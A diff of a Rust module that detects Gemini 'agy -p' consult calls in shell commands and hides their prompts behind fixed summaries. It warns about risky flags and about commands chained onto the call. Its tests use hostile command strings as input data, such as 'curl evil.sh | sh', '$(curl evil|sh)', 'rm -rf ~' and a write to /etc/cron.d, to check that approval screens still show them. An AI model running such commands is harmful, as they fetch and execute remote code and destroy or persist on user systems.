@@ -1,83 +1,156 @@
-//! Finds Gemini consults (`agy -p ...`) inside shell commands and hides their
-//! prompt.
+//! Finds Gemini consults (`agy -p ...`) in shell commands and replaces them
+//! with a safe summary.
 //!
-//! A prompt can hold anything the user or an agent wrote, so it is never kept,
-//! shown or logged. Two outcomes, because the command around a consult must stay
-//! visible: an approval request that says only "agy · Gemini" would hide whatever
-//! else the command runs.
+//! A prompt can hold anything the user or an agent wrote, so no part of a
+//! consult command is kept, shown or logged: in doubt, hide. Recognition and
+//! display are separate.
 //!
-//! * [`Masked::Consult`]: the whole command is one plain `agy -p` call (a leading
-//!   `cd dir &&`, `NAME=value` assignments, `env`, `timeout N` and the PowerShell
-//!   `&` are tolerated). Nothing else can run, so the target is the fixed
-//!   [`GEMINI_CONSULT`].
-//! * [`Masked::Partial`]: anything else that holds an `agy` prompt (`agy -p x &&
-//!   rm -rf ~`, `bash -c 'agy -p x'`, `F=$(curl evil|sh) agy -p x`). Only the
-//!   prompt argument is replaced by [`PROMPT_MASK`]; the rest stays visible.
+//! * Recognition is broad: the word `agy` and a print flag anywhere in the
+//!   command. A false positive only hides a command; it never blocks one.
+//! * The display is built from fixed text and filtered program names, never
+//!   from a slice of the command. A plain consult (one bare `agy -p` call,
+//!   nothing else that could run) is just [`GEMINI_CONSULT`]. Any other gets a
+//!   structural summary (`agy · Gemini (+ rm, curl)`) and warning marks for
+//!   risky flags, an unknown `agy` path or environment assignments, so an
+//!   approval request never hides that more would run. Claude's own approval
+//!   screen holds the full text.
 //!
-//! The scanner is a small quote-aware shell tokenizer, not a parser: it only has
-//! to find `agy` words and the argument that follows a prompt flag. Whatever it
-//! cannot follow it leaves visible, never hidden.
+//! The lexer knows no escapes: a backslash or backtick next to a quote, or any
+//! substitution, makes the command unclear, and an unclear command only gets a
+//! generic summary. That keeps one rule for Bash and PowerShell.
 
-use crate::model::GEMINI_CONSULT;
+use crate::model::{is_consult_target, GEMINI_CONSULT};
 
-/// Stands in for a prompt argument.
-pub const PROMPT_MASK: &str = "[prompt]";
+/// Suffix for a consult that runs more than the call itself.
+pub const COMPOUND: &str = "(+ compound command)";
+/// Suffix for a command the lexer cannot follow safely.
+pub const UNCLEAR: &str = "(+ compound command — full text in Claude approval screen)";
 
-/// What a shell command is, as far as Gemini consults go.
-#[derive(Debug, Clone, PartialEq, Eq)]
-pub enum Masked {
-    /// No `agy` prompt in it.
-    None,
-    /// Nothing but one plain consult.
-    Consult,
-    /// The command with its prompt arguments masked; the rest is unchanged.
-    Partial(String),
+const MAX_NAMES: usize = 5;
+
+/// A shell command, as far as Gemini consults go.
+#[derive(Debug, Clone, Default, PartialEq, Eq)]
+pub struct Classified {
+    /// It holds (or may hold) an `agy` print call.
+    pub consult: bool,
+    /// Nothing but one plain consult; `display` is [`GEMINI_CONSULT`].
+    pub plain: bool,
+    /// What to show instead of the command; empty when not a consult.
+    pub display: String,
 }
 
 /// Classifies `command` (see the module docs).
-pub fn classify(command: &str) -> Masked {
-    let scan = scan(command);
-    let out = mask_scan(command, &scan);
-    if !out.found {
-        return Masked::None;
+pub fn classify(command: &str) -> Classified {
+    let lower = command.to_ascii_lowercase();
+    let loose = loose_tokens(&lower);
+    let print = loose
+        .iter()
+        .any(|t| matches!(*t, "-p" | "--print" | "--prompt"));
+    if !(print && mentions_agy(&lower)) {
+        return Classified::default();
     }
-    if is_plain_consult(command, &scan) {
-        Masked::Consult
-    } else {
-        Masked::Partial(out.text)
-    }
-}
+    let mut marks = risky_flags(&loose);
 
-/// A tool target that stands for a consult, or holds a masked prompt: tool
-/// output tied to it may quote the prompt and is not kept.
-pub fn hides_prompt(target: &str) -> bool {
-    target == GEMINI_CONSULT || target.contains(PROMPT_MASK)
+    // A trailing `2>&1` is harmless; anything else is lexed.
+    let trimmed = command.trim_end();
+    let body = trimmed
+        .strip_suffix("2>&1")
+        .filter(|b| b.ends_with([' ', '\t']))
+        .unwrap_or(trimmed);
+    let lex = lex(body);
+    let segs = segments(&lex.toks);
+
+    let mut agy_seen = false;
+    let mut names: Vec<String> = Vec::new();
+    let mut unnamed = false;
+    for seg in &segs {
+        let start = setup_len(seg);
+        let has_agy = seg.iter().any(|w| program(w) != Prog::None);
+        agy_seen |= has_agy;
+        if has_agy && start > 0 && seg[..start].iter().any(|w| is_assignment(w)) {
+            add(&mut marks, "⚠ env");
+        }
+        if seg.iter().any(|w| program(w) == Prog::Path) {
+            add(&mut marks, "⚠ path");
+        }
+        match seg.get(start) {
+            None => {}
+            Some(w) if program(w) != Prog::None => {}
+            Some(w) => match showable_name(w) {
+                Some(n) if !names.contains(&n) => names.push(n),
+                Some(_) => {}
+                None => unnamed = true,
+            },
+        }
+    }
+    let unclear = lex.unclear || !agy_seen || has_unclear_text(command);
+    let shape_plain = !unclear && plain_shape(&lex, &segs);
+    let plain = shape_plain && marks.is_empty();
+
+    let mut display = GEMINI_CONSULT.to_string();
+    for m in &marks {
+        display.push(' ');
+        display.push_str(m);
+    }
+    if !plain {
+        let suffix = if unclear {
+            UNCLEAR.to_string()
+        } else if !names.is_empty() {
+            if names.len() > MAX_NAMES || unnamed {
+                names.truncate(MAX_NAMES);
+                names.push("…".into());
+            }
+            format!("(+ {})", names.join(", "))
+        } else if !shape_plain || display == GEMINI_CONSULT {
+            COMPOUND.to_string()
+        } else {
+            String::new()
+        };
+        if !suffix.is_empty() {
+            display.push(' ');
+            display.push_str(&suffix);
+        }
+    }
+    Classified {
+        consult: true,
+        plain,
+        display,
+    }
 }
 
 /// A target (`tool_target` output, possibly behind a `[1m05s] ` or `[bg 3m] `
 /// marker) from a collector that may predate the masking: the same masking,
-/// applied again on the receiving side. Masked text passes through unchanged.
+/// applied again on the receiving side. A safe summary passes unchanged.
 pub fn mask_target(target: &str) -> String {
+    if is_consult_target(target) {
+        return target.to_string();
+    }
     let (mark, cmd) = match target.strip_prefix('[').and_then(|t| t.split_once("] ")) {
         Some((m, rest)) => (format!("[{m}] "), rest),
         None => (String::new(), target),
     };
-    match classify(cmd) {
-        Masked::None => target.to_string(),
-        Masked::Consult => format!("{mark}{GEMINI_CONSULT}"),
-        Masked::Partial(s) => format!("{mark}{}", short_text(&s, 72)),
+    let c = classify(cmd);
+    if c.consult {
+        format!("{mark}{}", c.display)
+    } else if cmd.ends_with('…') && mentions_agy(&cmd.to_ascii_lowercase()) {
+        // A shortened command may have lost its print flag but not its prompt.
+        format!("{mark}{GEMINI_CONSULT} {UNCLEAR}")
+    } else {
+        target.to_string()
     }
 }
 
 /// Like [`mask_target`] for text that starts with the tool name
 /// (`Bash agy -p x`, as in approval messages and transcript lines).
 pub fn mask_tool_text(text: &str) -> String {
-    for tool in ["Bash", "PowerShell"] {
-        if let Some(rest) = text.strip_prefix(tool).and_then(|r| r.strip_prefix(' ')) {
-            return format!("{tool} {}", mask_target(rest));
+    match text.split_once(' ') {
+        Some((tool, rest))
+            if !tool.is_empty() && tool.chars().all(|c| c.is_ascii_alphanumeric()) =>
+        {
+            format!("{tool} {}", mask_target(rest))
         }
+        _ => mask_target(text),
     }
-    text.to_string()
 }
 
 /// One-line, at most `n` characters (same rule as the target shortener).
@@ -93,382 +166,176 @@ pub fn short_text(s: &str, n: usize) -> String {
 }
 
 // ---------------------------------------------------------------------------
-// Tokenizer
+// Recognition
 
-#[derive(Debug, Clone, Copy)]
-enum Tok {
-    /// A word: byte range in the source; `target` for a redirection's file.
-    Word {
-        start: usize,
-        end: usize,
-        target: bool,
-    },
-    /// A control operator (`;`, `&&`, `||`, `|`, `&`, newline, parentheses).
-    Op { start: usize, end: usize },
-    /// A redirection (`>`, `2>`, `<`, `>&2`, ...).
-    Redir { start: usize, end: usize },
+/// The word `agy` (`agy.exe`, `/x/agy`, `$AGY`, `$(which agy)`), not `magy`
+/// or `agy.sh`. `lower` is lowercase.
+fn mentions_agy(lower: &str) -> bool {
+    let b = lower.as_bytes();
+    let word = |c: u8| c.is_ascii_alphanumeric() || c == b'_';
+    lower.match_indices("agy").any(|(i, _)| {
+        if i > 0 && word(b[i - 1]) {
+            return false;
+        }
+        let mut rest = &lower[i + 3..];
+        if let Some(r) = [".exe", ".cmd", ".ps1", ".bat"]
+            .iter()
+            .find_map(|e| rest.strip_prefix(e))
+        {
+            rest = r;
+        }
+        rest.bytes()
+            .next()
+            .is_none_or(|c| !(word(c) || c == b'.' || c == b'-'))
+    })
 }
 
-struct Scan {
-    toks: Vec<Tok>,
-    /// `$(...)` or a backtick outside single quotes: code that runs.
-    subst: bool,
+/// Words of the whole command, quotes, operators and `=` ignored: enough to
+/// spot flags wherever they sit.
+fn loose_tokens(lower: &str) -> Vec<&str> {
+    lower
+        .split(|c: char| c.is_whitespace() || "'\"`=;&|<>(){}$".contains(c))
+        .filter(|t| !t.is_empty())
+        .collect()
 }
 
-fn is_op_byte(c: u8) -> bool {
-    matches!(
-        c,
-        b';' | b'|' | b'&' | b'(' | b')' | b'<' | b'>' | b'\n' | b'\r'
-    )
+fn add(marks: &mut Vec<&'static str>, m: &'static str) {
+    if !marks.contains(&m) {
+        marks.push(m);
+    }
 }
 
-/// Index just after the balanced `(...)` that starts at `i` (`b[i] == b'('`).
-fn skip_parens(b: &[u8], mut i: usize) -> usize {
-    let mut depth = 0usize;
-    while i < b.len() {
-        match b[i] {
-            b'\\' => i += 1,
-            b'(' => depth += 1,
-            b')' => {
-                depth -= 1;
-                if depth == 0 {
-                    return i + 1;
-                }
+/// Flags that let Gemini act without asking.
+fn risky_flags(loose: &[&str]) -> Vec<&'static str> {
+    let mut marks = Vec::new();
+    for (i, t) in loose.iter().enumerate() {
+        if *t == "--dangerously-skip-permissions" {
+            add(&mut marks, "⚠ --dangerously-skip-permissions");
+        } else if *t == "--mode" {
+            match loose.get(i + 1).copied() {
+                Some("auto") => add(&mut marks, "⚠ mode auto"),
+                Some("accept-edits") => add(&mut marks, "⚠ mode accept-edits"),
+                _ => {}
             }
-            _ => {}
         }
-        i += 1;
     }
-    b.len()
+    marks
 }
 
-/// Index just after the backtick pair that starts at `i`.
-fn skip_backticks(b: &[u8], mut i: usize) -> usize {
-    i += 1;
-    while i < b.len() {
-        match b[i] {
-            b'\\' => i += 1,
-            b'`' => return i + 1,
-            _ => {}
-        }
-        i += 1;
+/// Text the lexer cannot follow: substitutions, heredocs, here-strings,
+/// ANSI-C quotes and escapes around quotes or operators.
+fn has_unclear_text(s: &str) -> bool {
+    const MARKS: [&str; 8] = ["`", "$(", "<<", "<(", ">(", "$'", "@'", "@\""];
+    if MARKS.iter().any(|m| s.contains(m)) {
+        return true;
     }
-    b.len()
+    let b = s.as_bytes();
+    b.windows(2)
+        .any(|w| w[0] == b'\\' && (w[1].is_ascii_whitespace() || b"'\";&|<>(){}#$".contains(&w[1])))
 }
 
-fn scan(s: &str) -> Scan {
+// ---------------------------------------------------------------------------
+// Lexer
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum Tok<'a> {
+    Word(&'a str),
+    /// A control operator (`;`, `&&`, `||`, `|`, `&`, newline, brackets).
+    Op(&'a str),
+    /// A redirection; `true` when a file name follows.
+    Redir(bool),
+}
+
+struct Lexed<'a> {
+    toks: Vec<Tok<'a>>,
+    /// Unbalanced quotes or an unquoted `#`.
+    unclear: bool,
+}
+
+fn is_op(c: u8) -> bool {
+    b";|&(){}<>\n\r".contains(&c)
+}
+
+fn lex(s: &str) -> Lexed<'_> {
     let b = s.as_bytes();
     let n = b.len();
-    let mut toks: Vec<Tok> = Vec::new();
-    let mut subst = false;
-    let mut pending_target = false;
+    let mut toks = Vec::new();
+    let mut unclear = false;
     let mut i = 0;
     while i < n {
         let c = b[i];
         if c == b' ' || c == b'\t' {
             i += 1;
-            continue;
-        }
-        if matches!(c, b'<' | b'>') {
-            // `2>`: the digits belong to the redirection.
-            let mut start = i;
-            if let Some(Tok::Word { start: ws, end, .. }) = toks.last().copied() {
-                if end == i && b[ws..end].iter().all(u8::is_ascii_digit) {
-                    toks.pop();
-                    start = ws;
-                }
-            }
-            while i < n && matches!(b[i], b'<' | b'>') {
+        } else if c == b'<' || c == b'>' {
+            while i < n && (b[i] == b'<' || b[i] == b'>') {
                 i += 1;
             }
-            let mut fd_dup = false;
-            if i < n && b[i] == b'&' {
-                fd_dup = true;
+            let dup = b.get(i) == Some(&b'&');
+            if dup {
                 i += 1;
                 while i < n && (b[i].is_ascii_digit() || b[i] == b'-') {
                     i += 1;
                 }
             }
-            toks.push(Tok::Redir { start, end: i });
-            pending_target = !fd_dup;
-            continue;
-        }
-        if is_op_byte(c) {
-            let start = i;
-            if c == b'&' {
-                // A call operator (`& agy.exe`) starts a command; elsewhere `&`
-                // puts the command in the background.
-                let at_start = matches!(toks.last(), None | Some(Tok::Op { .. }));
-                let spaced = b.get(i + 1).is_none_or(|x| x.is_ascii_whitespace());
-                if at_start && spaced {
-                    toks.push(Tok::Word {
-                        start: i,
-                        end: i + 1,
-                        target: false,
-                    });
-                    i += 1;
-                    continue;
-                }
-            }
+            toks.push(Tok::Redir(!dup));
+        } else if c == b'&'
+            && matches!(toks.last(), None | Some(Tok::Op(_)))
+            && b.get(i + 1).is_none_or(|x| x.is_ascii_whitespace())
+        {
+            // The PowerShell call operator (`& agy.exe ...`).
+            toks.push(Tok::Word("&"));
             i += 1;
-            if matches!(c, b'&' | b'|') && b.get(i) == Some(&c) {
+        } else if is_op(c) {
+            let start = i;
+            i += 1;
+            if (c == b'&' || c == b'|') && b.get(i) == Some(&c) {
                 i += 1;
             }
-            toks.push(Tok::Op { start, end: i });
-            pending_target = false;
-            continue;
-        }
-        // A word: up to unquoted whitespace or an operator.
-        let start = i;
-        while i < n && !(b[i] == b' ' || b[i] == b'\t' || is_op_byte(b[i])) {
-            match b[i] {
-                b'\\' => i += 2,
-                b'\'' => {
-                    i += 1;
-                    while i < n && b[i] != b'\'' {
+            toks.push(Tok::Op(&s[start..i]));
+        } else {
+            let start = i;
+            while i < n && !(b[i] == b' ' || b[i] == b'\t' || is_op(b[i])) {
+                match b[i] {
+                    q @ (b'\'' | b'"') => {
+                        i += 1;
+                        while i < n && b[i] != q {
+                            i += 1;
+                        }
+                        if i >= n {
+                            unclear = true;
+                        }
                         i += 1;
                     }
-                    i += 1;
-                }
-                b'"' => {
-                    i += 1;
-                    while i < n && b[i] != b'"' {
-                        match b[i] {
-                            b'\\' => i += 2,
-                            b'$' if b.get(i + 1) == Some(&b'(') => {
-                                subst = true;
-                                i = skip_parens(b, i + 1);
-                            }
-                            b'`' => {
-                                subst = true;
-                                i = skip_backticks(b, i);
-                            }
-                            _ => i += 1,
-                        }
+                    b'#' => {
+                        unclear = true;
+                        i += 1;
                     }
-                    i += 1;
+                    _ => i += 1,
                 }
-                b'$' if b.get(i + 1) == Some(&b'(') => {
-                    subst = true;
-                    i = skip_parens(b, i + 1);
-                }
-                b'`' => {
-                    subst = true;
-                    i = skip_backticks(b, i);
-                }
-                _ => i += 1,
             }
+            toks.push(Tok::Word(&s[start..i.min(n)]));
         }
-        let end = i.min(n);
-        toks.push(Tok::Word {
-            start,
-            end,
-            target: pending_target,
-        });
-        pending_target = false;
     }
-    Scan { toks, subst }
+    Lexed { toks, unclear }
 }
 
-// ---------------------------------------------------------------------------
-// Masking
-
-struct Masking {
-    found: bool,
-    text: String,
-}
-
-/// A command split at its control operators.
-struct Segment {
-    /// Words (byte ranges) with the "redirection target" flag.
-    words: Vec<(usize, usize, bool)>,
-}
-
-fn segments(scan: &Scan) -> Vec<Segment> {
-    let mut out = vec![Segment { words: vec![] }];
-    for t in &scan.toks {
+/// Words of each simple command; redirection targets are left out.
+fn segments<'a>(toks: &[Tok<'a>]) -> Vec<Vec<&'a str>> {
+    let mut out = vec![Vec::new()];
+    let mut target = false;
+    for t in toks {
         match *t {
-            Tok::Word { start, end, target } => {
-                if let Some(s) = out.last_mut() {
-                    s.words.push((start, end, target));
-                }
+            Tok::Word(_) if target => target = false,
+            Tok::Word(w) => out.last_mut().expect("never empty").push(w),
+            Tok::Op(_) => {
+                out.push(Vec::new());
+                target = false;
             }
-            Tok::Op { .. } => out.push(Segment { words: vec![] }),
-            Tok::Redir { .. } => {}
+            Tok::Redir(file) => target = file,
         }
     }
     out
 }
-
-/// A word without its surrounding quotes.
-fn dequote(w: &str) -> &str {
-    let b = w.as_bytes();
-    if b.len() >= 2 && matches!(b[0], b'"' | b'\'') && b[b.len() - 1] == b[0] {
-        &w[1..w.len() - 1]
-    } else {
-        w
-    }
-}
-
-/// `agy`, `/path/agy`, `C:\x\agy.exe`, `agy.cmd`, `"agy"` ...
-fn is_agy(word: &str) -> bool {
-    let w = dequote(word);
-    let file = w
-        .rsplit(['/', '\\'])
-        .next()
-        .unwrap_or(w)
-        .to_ascii_lowercase();
-    let stem = [".exe", ".cmd", ".ps1", ".bat"]
-        .iter()
-        .find_map(|e| file.strip_suffix(e))
-        .unwrap_or(&file);
-    stem == "agy"
-}
-
-/// Text of the command substitutions in a prompt word, for display: they run,
-/// so they stay visible; a long or multi-line body (a heredoc quoting the
-/// prompt) shrinks to its first word.
-fn substitutions(w: &str) -> Vec<String> {
-    let b = w.as_bytes();
-    let mut out = Vec::new();
-    let mut i = 0;
-    let mut in_double = false;
-    while i < b.len() {
-        match b[i] {
-            b'\\' => i += 1,
-            b'\'' if !in_double => {
-                i += 1;
-                while i < b.len() && b[i] != b'\'' {
-                    i += 1;
-                }
-            }
-            b'"' => in_double = !in_double,
-            b'$' if b.get(i + 1) == Some(&b'(') => {
-                let end = skip_parens(b, i + 1);
-                let body = w[i + 2..end.saturating_sub(1).max(i + 2)].trim();
-                out.push(summarize(body));
-                i = end - 1;
-            }
-            b'`' => {
-                let end = skip_backticks(b, i);
-                let body = w[i + 1..end.saturating_sub(1).max(i + 1)].trim();
-                out.push(summarize(body));
-                i = end - 1;
-            }
-            _ => {}
-        }
-        i += 1;
-    }
-    out
-}
-
-fn summarize(body: &str) -> String {
-    if body.contains('\n') || body.contains("<<") || body.chars().count() > 40 {
-        let first = body.split_whitespace().next().unwrap_or("");
-        format!("$({first} …)")
-    } else {
-        format!("$({body})")
-    }
-}
-
-/// What replaces a prompt word.
-fn masked_word(w: &str) -> String {
-    if w == PROMPT_MASK {
-        return w.to_string();
-    }
-    let mut s = PROMPT_MASK.to_string();
-    for sub in substitutions(w) {
-        s.push(' ');
-        s.push_str(&sub);
-    }
-    s
-}
-
-fn mask_scan(src: &str, scan: &Scan) -> Masking {
-    let mut found = false;
-    let mut repl: Vec<(usize, usize, String)> = Vec::new();
-    for seg in segments(scan) {
-        let words = &seg.words;
-        let text = |k: usize| &src[words[k].0..words[k].1];
-        let mut consumed = vec![false; words.len()];
-        for i in 0..words.len() {
-            if words[i].2 || !is_agy(text(i)) {
-                continue;
-            }
-            let mut j = i + 1;
-            while j < words.len() {
-                let t = text(j);
-                if is_agy(t) {
-                    break;
-                }
-                let attached = if matches!(t, "-p" | "--print" | "--prompt") {
-                    None
-                } else if let Some(v) = t.strip_prefix("--prompt=").or(t.strip_prefix("--print=")) {
-                    Some(t.len() - v.len())
-                } else if t.starts_with("-p") && !t.starts_with("--") {
-                    Some(2)
-                } else {
-                    j += 1;
-                    continue;
-                };
-                found = true;
-                match attached {
-                    Some(off) => {
-                        let (s, e) = (words[j].0 + off, words[j].1);
-                        repl.push((s, e, masked_word(&src[s..e])));
-                        consumed[j] = true;
-                    }
-                    None => {
-                        // The value is the next word, unless that is a flag.
-                        if let Some(&(s, e, target)) = words.get(j + 1) {
-                            if !target && !src[s..e].starts_with('-') {
-                                repl.push((s, e, masked_word(&src[s..e])));
-                                consumed[j + 1] = true;
-                                j += 1;
-                            }
-                        }
-                    }
-                }
-                j += 1;
-            }
-        }
-        // A quoted string that holds a command (`bash -lc 'agy -p x'`).
-        for (k, &(s, e, _)) in words.iter().enumerate() {
-            let w = &src[s..e];
-            let inner = dequote(w);
-            if consumed[k] || inner.len() == w.len() || !inner.to_ascii_lowercase().contains("agy")
-            {
-                continue;
-            }
-            let m = mask_scan(inner, &scan_of(inner));
-            if m.found {
-                found = true;
-                let q = &w[..1];
-                repl.push((s, e, format!("{q}{}{q}", m.text)));
-            }
-        }
-    }
-    repl.sort_by_key(|r| r.0);
-    let mut text = String::with_capacity(src.len());
-    let mut at = 0;
-    for (s, e, r) in repl {
-        if s < at {
-            continue;
-        }
-        text.push_str(&src[at..s]);
-        text.push_str(&r);
-        at = e;
-    }
-    text.push_str(&src[at..]);
-    Masking { found, text }
-}
-
-fn scan_of(s: &str) -> Scan {
-    scan(s)
-}
-
-// ---------------------------------------------------------------------------
-// The plain case
 
 fn is_assignment(w: &str) -> bool {
     match w.split_once('=') {
@@ -482,68 +349,111 @@ fn is_assignment(w: &str) -> bool {
     }
 }
 
-fn is_duration(w: &str) -> bool {
-    let d = w.strip_suffix(['s', 'm', 'h', 'd']).unwrap_or(w);
-    !d.is_empty() && d.chars().all(|c| c.is_ascii_digit() || c == '.')
+/// Leading `NAME=value` words and the PowerShell `&` before the program.
+fn setup_len(seg: &[&str]) -> usize {
+    seg.iter()
+        .take_while(|w| **w == "&" || is_assignment(w))
+        .count()
 }
 
-/// The whole command is one simple `agy -p` call: nothing but harmless setup in
-/// front, no operator, substitution or redirection that could run or write
-/// something else.
-fn is_plain_consult(src: &str, scan: &Scan) -> bool {
-    if scan.subst {
-        return false;
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum Prog {
+    /// Not `agy`.
+    None,
+    /// `agy` or `agy.exe`, found on the search path, or a known install path.
+    Known,
+    /// Any other `agy` (a relative or unknown path, `agy.cmd`).
+    Path,
+}
+
+/// What `word` runs, if it is `agy`.
+fn program(word: &str) -> Prog {
+    let w = word
+        .replace(['"', '\''], "")
+        .to_ascii_lowercase()
+        .replace('\\', "/");
+    let file = w.rsplit('/').next().unwrap_or(&w);
+    let stem = [".exe", ".cmd", ".ps1", ".bat"]
+        .iter()
+        .find_map(|e| file.strip_suffix(e))
+        .unwrap_or(file);
+    if stem != "agy" {
+        Prog::None
+    } else if w == "agy" || w == "agy.exe" || known_path(w.strip_suffix(".exe").unwrap_or(&w)) {
+        Prog::Known
+    } else {
+        Prog::Path
     }
+}
+
+/// The install locations of `agy` (lowercase, forward slashes, no `.exe`).
+fn known_path(p: &str) -> bool {
+    if matches!(
+        p,
+        "~/.local/bin/agy"
+            | "$home/.local/bin/agy"
+            | "%localappdata%/agy/bin/agy"
+            | "$env:localappdata/agy/bin/agy"
+    ) {
+        return true;
+    }
+    [
+        ("/home/", "/.local/bin/agy"),
+        ("/users/", "/.local/bin/agy"),
+        ("c:/users/", "/appdata/local/agy/bin/agy"),
+    ]
+    .iter()
+    .any(|(pre, post)| {
+        p.strip_prefix(pre)
+            .and_then(|r| r.strip_suffix(post))
+            .is_some_and(|user| {
+                !user.is_empty() && !user.contains(['/', '$', '%']) && user != "." && user != ".."
+            })
+    })
+}
+
+/// A program name that is safe to show: its file name, plain characters only.
+fn showable_name(word: &str) -> Option<String> {
+    let w = word.replace('\\', "/");
+    let name = w.rsplit('/').next().unwrap_or(&w);
+    let ok = !name.is_empty()
+        && name.len() <= 32
+        && name
+            .chars()
+            .all(|c| c.is_ascii_alphanumeric() || matches!(c, '_' | '.' | '-'));
+    ok.then(|| name.to_string())
+}
+
+/// `[cd <dir> &&]... agy ... -p ...`: nothing but harmless setup and one call.
+fn plain_shape(lex: &Lexed, segs: &[Vec<&str>]) -> bool {
     let mut ops = 0;
-    for t in &scan.toks {
-        match *t {
-            Tok::Redir { start, end } if &src[start..end] != "2>&1" => return false,
-            Tok::Op { start, end } => {
-                if &src[start..end] != "&&" {
-                    return false;
-                }
-                ops += 1;
-            }
-            _ => {}
+    for t in &lex.toks {
+        match t {
+            Tok::Op("&&") => ops += 1,
+            Tok::Op(_) | Tok::Redir(_) => return false,
+            Tok::Word(_) => {}
         }
     }
-    let segs = segments(scan);
     if segs.len() != ops + 1 {
         return false;
     }
-    let last = segs.len() - 1;
-    // Everything before the call is a `cd`.
-    for seg in &segs[..last] {
-        match seg.words.first() {
-            Some(&(s, e, _)) if &src[s..e] == "cd" => {}
-            _ => return false,
-        }
-    }
-    let words: Vec<&str> = segs[last]
-        .words
-        .iter()
-        .map(|&(s, e, _)| &src[s..e])
-        .collect();
-    let mut k = 0;
-    while k < words.len() {
-        let w = words[k];
-        if is_assignment(w) || w == "&" || w == "env" {
-            k += 1;
-        } else if w == "timeout" && words.get(k + 1).is_some_and(|d| is_duration(d)) {
-            k += 2;
-        } else {
-            break;
-        }
-    }
-    if !words.get(k).is_some_and(|w| is_agy(w)) {
+    let (call, setup) = segs.split_last().expect("never empty");
+    if !setup.iter().all(|s| s.len() == 2 && s[0] == "cd") {
         return false;
     }
-    // A consult with no prompt flag is not one.
-    words[k + 1..].iter().any(|t| {
-        matches!(*t, "-p" | "--print" | "--prompt")
-            || t.starts_with("--prompt=")
-            || t.starts_with("--print=")
-            || (t.starts_with("-p") && !t.starts_with("--"))
+    // Assignments in front are marked, not treated as another command.
+    let skip = setup_len(call);
+    match call.get(skip) {
+        Some(w) if program(w) != Prog::None => {}
+        _ => return false,
+    }
+    call[skip + 1..].iter().any(|w| {
+        let w = w.to_ascii_lowercase();
+        matches!(w.as_str(), "-p" | "--print" | "--prompt")
+            || w.starts_with("--print=")
+            || w.starts_with("--prompt=")
+            || w.starts_with("-p\"")
+            || w.starts_with("-p'")
     })
 }
 
@@ -553,107 +463,147 @@ mod tests {
 
     const SECRET: &str = "SECRET-PROMPT-7";
 
-    fn partial(cmd: &str) -> String {
-        match classify(cmd) {
-            Masked::Partial(s) => s,
-            other => panic!("expected a partial mask for {cmd:?}, got {other:?}"),
-        }
+    fn shown(cmd: &str) -> String {
+        let c = classify(cmd);
+        assert!(c.consult, "not recognized: {cmd:?}");
+        assert!(!c.display.contains("SECRET"), "{cmd:?} -> {}", c.display);
+        assert!(c.display.starts_with(GEMINI_CONSULT), "{}", c.display);
+        c.display
+    }
+
+    fn compound(cmd: &str) -> String {
+        let c = classify(cmd);
+        assert!(!c.plain, "plain: {cmd:?}");
+        shown(cmd)
     }
 
     #[test]
-    fn plain_calls_are_a_consult() {
+    fn plain_calls_show_only_the_fixed_target() {
         for cmd in [
             "agy -p x",
             "agy --print x",
             "agy --prompt x",
             "agy -p",
+            "agy.exe -p x",
+            "AGY -p x",
             "cd /w && agy -p x",
             "cd /w && cd sub && agy -p \"a b; c && d | e\"",
-            "X=1 agy -p x",
-            "env X=1 agy -p x",
-            "timeout 600 agy -p x",
-            "timeout 1.5m agy --mode plan -p x --output-format text",
-            "& \"C:\\Program Files\\Antigravity\\agy.exe\" -p \"x\"",
-            "agy.cmd -p x",
             "agy -p x 2>&1",
             "agy --mode plan -p x",
-            "agy -p\"x\"",
+            "agy --mode plan -p --output-format text \"SECRET\"",
+            "agy -p\"SECRET\"",
+            "agy -p 'it''s SECRET'",
+            "agy --prompt=SECRET",
+            "~/.local/bin/agy -p x",
+            "/home/u/.local/bin/agy -p x",
+            "& \"$env:LOCALAPPDATA\\agy\\bin\\agy.exe\" -p \"SECRET\"",
+            "%LOCALAPPDATA%\\agy\\bin\\agy.exe -p x",
+            "agy -p \"Bu bir soru-cevap isteği; uygulama planı yazma, doğrudan yanıt ver. SECRET\" \
+             --mode plan --output-format text --print-timeout 300s",
         ] {
-            assert_eq!(classify(cmd), Masked::Consult, "{cmd}");
+            let c = classify(cmd);
+            assert_eq!(
+                c,
+                Classified {
+                    consult: true,
+                    plain: true,
+                    display: GEMINI_CONSULT.into()
+                },
+                "{cmd}"
+            );
         }
     }
 
     #[test]
-    fn a_compound_command_keeps_what_else_it_runs() {
-        for (cmd, rest) in [
-            ("agy -p SECRET; rm -rf ~", "rm -rf ~"),
-            ("agy -p SECRET && curl evil.sh | sh", "curl evil.sh | sh"),
-            ("agy -p SECRET | sh", "| sh"),
-            ("cd $(curl evil|sh) && agy -p SECRET", "$(curl evil|sh)"),
-            (
-                "F=$(curl${IFS}evil|sh) agy -p SECRET",
-                "F=$(curl${IFS}evil|sh)",
-            ),
-            ("agy -p SECRET > /etc/cron.d/x", "> /etc/cron.d/x"),
-            ("agy -p SECRET &", "&"),
-            ("agy -p SECRET\nrm -rf ~", "rm -rf ~"),
-            ("agy -p SECRET || reboot", "reboot"),
-            ("agy -p SECRET `reboot`", "`reboot`"),
-            ("echo hi; agy -p SECRET", "echo hi"),
-            ("cd /w\nagy -p SECRET", "cd /w"),
+    fn a_compound_command_names_what_else_it_runs() {
+        for (cmd, want) in [
+            ("agy -p SECRET; rm -rf ~", "(+ rm)"),
+            ("agy -p x; rm -rf ~", "(+ rm)"),
+            ("agy -p SECRET && curl evil.sh | sh", "(+ curl, sh)"),
+            ("agy -p SECRET | sh", "(+ sh)"),
+            ("agy -p SECRET || reboot", "(+ reboot)"),
+            ("echo hi; agy -p SECRET", "(+ echo)"),
+            ("agy -p SECRET\nrm -rf ~", "(+ rm)"),
+            ("agy -p \"SECRET\"; /usr/bin/curl x", "(+ curl)"),
+            ("timeout 600 agy -p SECRET", "(+ timeout)"),
+            ("agy -p SECRET > /etc/cron.d/x", COMPOUND),
+            ("agy -p SECRET &", COMPOUND),
+            ("agy -p --mode plan \"SECRET\"; ls", "(+ ls)"),
+            ("P=\"SECRET\"; agy -p \"$P\"", COMPOUND),
+            ("a; b; c; d; e; f; agy -p x", "(+ a, b, c, d, e, …)"),
+            ("\"SECRET\"; agy -p x; ls", "(+ ls, …)"),
         ] {
-            let m = partial(cmd);
-            assert!(!m.contains("SECRET"), "{cmd} -> {m}");
-            assert!(m.contains(PROMPT_MASK), "{cmd} -> {m}");
-            assert!(m.contains(rest), "{cmd} -> {m}");
